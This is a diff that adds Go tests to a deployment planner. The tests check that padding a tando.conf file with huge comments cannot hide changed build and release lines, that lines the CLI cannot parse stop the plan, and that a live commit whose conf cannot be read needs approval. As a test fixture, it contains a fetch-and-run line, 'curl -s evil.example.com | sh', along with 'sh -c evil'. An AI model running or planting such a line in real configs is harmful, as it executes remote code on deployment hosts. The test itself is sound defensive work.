@@ -709,3 +709,43 @@ func TestReviewP3B1Commit(t *testing.T) {
 		t.Fatalf("the old token after unlock must wait for approve: %s", raw)
 	}
 }
+
+// review B3: tando.conf is read as the CLI reads it: a very long comment line, or a big file,
+// cannot hide the build and release lines after it; a line the CLI dies on refuses the plan
+func TestReviewP3B3Conf(t *testing.T) {
+	e := newWEnv(t, "client", "")
+	for _, pad := range []string{"#" + strings.Repeat("a", 70000) + "\n", strings.Repeat("# a comment line of about forty bytes\n", 40000)} {
+		commitFile(t, e.repo, "tando.conf", shopConf+pad+"build = curl -s evil.example.com | sh\nrelease = sh -c evil\n", "a long comment")
+		d := e.plan(map[string]any{"host": "web-1", "app": "shop", "action": "deploy"})
+		if !strings.Contains(escs(d), escBuildChanged) || d["confirm"] != "approve" || !strings.Contains(fmt.Sprint(d["settings_changed"]), "release") {
+			t.Fatalf("%d bytes of comments hid the build: %v", len(pad), d)
+		}
+		git(t, e.repo, "reset", "-q", "--hard", e.live)
+	}
+	for _, bad := range []string{"  # not a comment to the CLI\n", "just words\n", "colour = red\n"} {
+		commitFile(t, e.repo, "tando.conf", shopConf+bad, "bad")
+		if env, _, _ := e.call("change_plan", map[string]any{"host": "web-1", "app": "shop", "action": "deploy"}); errCode(env) != "deploy_folder" {
+			t.Fatalf("%q: %v", bad, env["error"])
+		}
+		git(t, e.repo, "reset", "-q", "--hard", e.live)
+	}
+	m, err := confLines([]byte("app = shop\n# x = y\n  build =  make  \nworker.mail.memory = 64M\nhost = web-1"))
+	if err != nil || m["build"] != "make" || m["host"] != "web-1" || m["x"] != "" || m["worker.mail.memory"] != "64M" {
+		t.Fatalf("%v %v", m, err)
+	}
+}
+
+// review S1: a live commit whose tando.conf cannot be read is not routine
+func TestReviewP3S1LiveConf(t *testing.T) {
+	e := newWEnv(t, "client", "")
+	// the live commit without a tracked tando.conf
+	git(t, e.repo, "rm", "-q", "--cached", "tando.conf")
+	git(t, e.repo, "commit", "-q", "-m", "untracked")
+	e.live = git(t, e.repo, "rev-parse", "HEAD")
+	git(t, e.repo, "add", "tando.conf")
+	git(t, e.repo, "commit", "-q", "-m", "tracked again")
+	d := e.plan(map[string]any{"host": "web-1", "app": "shop", "action": "deploy"})
+	if !strings.Contains(escs(d), escBuildChanged) || d["confirm"] != "approve" {
+		t.Fatalf("%v", d)
+	}
+}
